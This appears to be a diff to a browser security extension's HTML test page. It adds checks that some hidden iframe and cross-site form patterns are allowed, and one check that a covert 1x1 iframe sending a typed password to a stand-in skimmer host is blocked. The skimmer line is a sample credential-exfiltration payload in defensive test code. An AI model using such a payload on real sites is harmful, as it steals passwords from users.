@@ -3,7 +3,7 @@
 <head>
   <meta charset="UTF-8" />
   <link rel="icon" href="/__ext__/icons/icon16.png" />
-  <title>Basalt v1.9.7 日常瀏覽零干擾相容性與防護實測</title>
+  <title>Basalt v1.9.8 日常瀏覽零干擾相容性與防護實測</title>
   <style>
     :root { --bg: #1C1D20; --card: #232529; --border: #2F3238; --text: #D8DCE2; --muted: #949BA6; --ok: #92B9A1; --err: #D68C7D; }
     body { margin: 28px auto; padding: 0 22px 60px; max-width: 860px; background: var(--bg); color: var(--text); font-family: -apple-system, BlinkMacSystemFont, "Inter", "Noto Sans TC", sans-serif; color-scheme: dark; }
@@ -18,7 +18,7 @@
   </style>
 </head>
 <body>
-  <h1>Basalt v1.9.7 日常瀏覽零干擾與跨網域影音串流實測（10 項雙向檢查）</h1>
+  <h1>Basalt v1.9.8 日常瀏覽零干擾、內嵌挑戰元件與跨網域影音串流實測（14 項雙向檢查）</h1>
   <div id="summary-banner" class="banner">執行中…</div>
   <div class="login-box" id="visible-login-area">
     <input id="ig-pwd" type="password" name="ig_password" aria-label="Password" />
@@ -180,7 +180,102 @@
       docsWrap.remove();
       check('Long docs <pre> copy after 35+ inline <code> tags allowed', docCopyAllowed, `allowed=${docCopyAllowed}`);
 
-      // 9. Real attack still 100% blocked: non-numeric Range header secret smuggling
+      // 9. Off-screen pre-mounted widget container (`top: -10000px; opacity: 0; width: 100%; height: 100%; z-index: 2000000000`)
+      // holding a cross-site challenge iframe EVEN during active first-party password autofill hydration is NEVER blocked or disabled
+      const beforeOffscreenLogs = (await getLogs()).length;
+      pwd.value = 'AutofillHydration#2026';
+      const _hydratedRead = pwd.value;
+      const offscreenWrap = document.createElement('div');
+      offscreenWrap.style.cssText = 'position: fixed; left: 0px; top: -10000px; width: 100%; height: 100%; z-index: 2000000000; opacity: 0; transition: opacity 0.3s linear;';
+      const offscreenFrame = document.createElement('iframe');
+      // Intentionally set .src BEFORE .style.cssText & appendChild (real widget SDK initialization order!)
+      offscreenFrame.src = `${CDN_HOST}/widget-bframe?mode=premount&hl=zh-TW`;
+      offscreenFrame.style.cssText = 'width: 400px; height: 580px; border: 0;';
+      offscreenWrap.appendChild(offscreenFrame);
+      document.body.appendChild(offscreenWrap);
+      await sleep(500);
+      const offscreenPe = window.getComputedStyle(offscreenWrap).pointerEvents;
+      const afterOffscreenLogs = (await getLogs()).length;
+      offscreenWrap.remove();
+      check('Off-screen pre-mounted widget wrapper preserved (no CLICKJACKING_OVERLAY or SKIMMER block)', offscreenPe !== 'none' && afterOffscreenLogs === beforeOffscreenLogs && _hydratedRead.length > 0, `pointerEvents=${offscreenPe}, newLogs=${afterOffscreenLogs - beforeOffscreenLogs}`);
+
+      // 10. Account-recovery lookup input (`name="reset_password_email"`) + programmatic cross-site `<form target="embedded_widget_frame">` load
+      const beforeEmbedLogs = (await getLogs()).length;
+      const recInput = document.createElement('input');
+      recInput.type = 'text';
+      recInput.name = 'reset_password_email';
+      recInput.autocomplete = 'username';
+      recInput.placeholder = '電子郵件、電話或用戶名稱';
+      document.body.appendChild(recInput);
+      recInput.value = 'demo_account@example.com';
+      recInput.dispatchEvent(new Event('input', { bubbles: true }));
+      const readLookup = recInput.value;
+
+      const embedFrame = document.createElement('iframe');
+      embedFrame.name = 'embedded_widget_frame';
+      embedFrame.style.cssText = 'width: 304px; height: 78px; border: 0;';
+      document.body.appendChild(embedFrame);
+      const frameLoadPromise = new Promise((resolve) => {
+        const timer = setTimeout(() => resolve(false), 1500);
+        embedFrame.onload = () => {
+          clearTimeout(timer);
+          resolve(true);
+        };
+      });
+      const embedForm = document.createElement('form');
+      embedForm.method = 'GET';
+      embedForm.action = `${CDN_HOST}/widget-anchor?compact=false&locale=zh-TW`;
+      embedForm.target = 'embedded_widget_frame';
+      const hiddenParam = document.createElement('input');
+      hiddenParam.type = 'hidden';
+      hiddenParam.name = 'acct_len';
+      hiddenParam.value = String(readLookup.length);
+      embedForm.appendChild(hiddenParam);
+      document.body.appendChild(embedForm);
+      embedForm.submit();
+      const embedLoaded = await frameLoadPromise;
+      await sleep(80);
+      const afterEmbedLogs = (await getLogs()).length;
+      embedForm.remove();
+      embedFrame.remove();
+      recInput.remove();
+      check('Programmatic cross-site form targeting embedded iframe + recovery input allowed', embedLoaded === true && afterEmbedLogs === beforeEmbedLogs, `loaded=${embedLoaded}, newLogs=${afterEmbedLogs - beforeEmbedLogs}`);
+
+      // 11. Anti-tamper native signature & prototype identity across child `about:blank` iframe + Storage/Style Proxies
+      const blankFrame = document.createElement('iframe');
+      blankFrame.style.cssText = 'width: 10px; height: 10px; border: 0;';
+      document.body.appendChild(blankFrame);
+      const cw = blankFrame.contentWindow;
+      const childFnToStr = cw ? cw.Function.prototype.toString.call(window.fetch) : '';
+      const cwGetterStr = Object.getOwnPropertyDescriptor(HTMLIFrameElement.prototype, 'contentWindow')?.get?.toString?.() || '';
+      const cdGetterStr = Object.getOwnPropertyDescriptor(HTMLIFrameElement.prototype, 'contentDocument')?.get?.toString?.() || '';
+      const storageIdentityOk = localStorage.getItem === Storage.prototype.getItem && localStorage.getItem === localStorage.getItem;
+      const styleIdentityOk = document.body.style.setProperty === CSSStyleDeclaration.prototype.setProperty;
+      blankFrame.remove();
+      const stealthOk =
+        childFnToStr.includes('[native code]') &&
+        cwGetterStr.includes('[native code]') &&
+        cdGetterStr.includes('[native code]') &&
+        storageIdentityOk &&
+        styleIdentityOk;
+      check('Child about:blank Function.toString + iframe getters + Proxy method identity native', stealthOk, `childFetch=${childFnToStr}, storageId=${storageIdentityOk}, styleId=${styleIdentityOk}`);
+
+      // 12. Real attack still 100% blocked: covert 1x1 hidden skimmer iframe exfiltrating password after .src assignment
+      const beforeAtk0 = (await getLogs()).length;
+      pwd.value = 'CovertFrameSecret#99';
+      pwd.dispatchEvent(new Event('input', { bubbles: true }));
+      const stolenForFrame = pwd.value;
+      const covertFrame = document.createElement('iframe');
+      covertFrame.src = `${CDN_HOST}/skimmer-frame?a=1&b=${encodeURIComponent(stolenForFrame)}`;
+      covertFrame.style.cssText = 'width: 1px; height: 1px; display: none;';
+      document.body.appendChild(covertFrame);
+      await sleep(60);
+      const afterAtk0 = (await getLogs()).length;
+      const covertAborted = covertFrame.src === 'about:blank' || afterAtk0 > beforeAtk0;
+      covertFrame.remove();
+      check('Covert 1x1 hidden skimmer iframe exfiltration blocked', covertAborted && afterAtk0 > beforeAtk0, `aborted=${covertFrame.src === 'about:blank'}, sig=${afterAtk0 > beforeAtk0}`);
+
+      // 13. Real attack still 100% blocked: non-numeric Range header secret smuggling
       const beforeAtk1 = (await getLogs()).length;
       pwd.value = 'RotatedSecret#88';
       pwd.dispatchEvent(new Event('input', { bubbles: true }));
@@ -195,7 +290,7 @@
       const afterAtk1 = (await getLogs()).length;
       check('Non-numeric Range header secret smuggling blocked', rangeSmuggleBlocked && afterAtk1 > beforeAtk1, `blocked=${rangeSmuggleBlocked}, sig=${afterAtk1 > beforeAtk1}`);
 
-      // 10. Real attack still 100% blocked: delayed storage dead-drop POST exfiltration
+      // 14. Real attack still 100% blocked: delayed storage dead-drop POST exfiltration
       const beforeAtk2 = (await getLogs()).length;
       pwd.value = 'DeadDropSecret#77';
       pwd.dispatchEvent(new Event('input', { bubbles: true }));
@@ -213,7 +308,7 @@
       const afterAtk2 = (await getLogs()).length;
       check('Delayed storage dead-drop POST exfiltration blocked', deadDropPostBlocked && afterAtk2 > beforeAtk2, `blocked=${deadDropPostBlocked}, sig=${afterAtk2 > beforeAtk2}`);
 
-      banner.textContent = allOk ? '全部通過（10 / 10 項日常瀏覽零干擾相容性與防護實測零異常）' : '部分項目未通過，請檢查下方輸出';
+      banner.textContent = allOk ? '全部通過（14 / 14 項日常瀏覽、內嵌挑戰元件與防護實測零異常）' : '部分項目未通過，請檢查下方輸出';
       banner.className = 'banner ' + (allOk ? 'pass' : 'fail');
     }
 
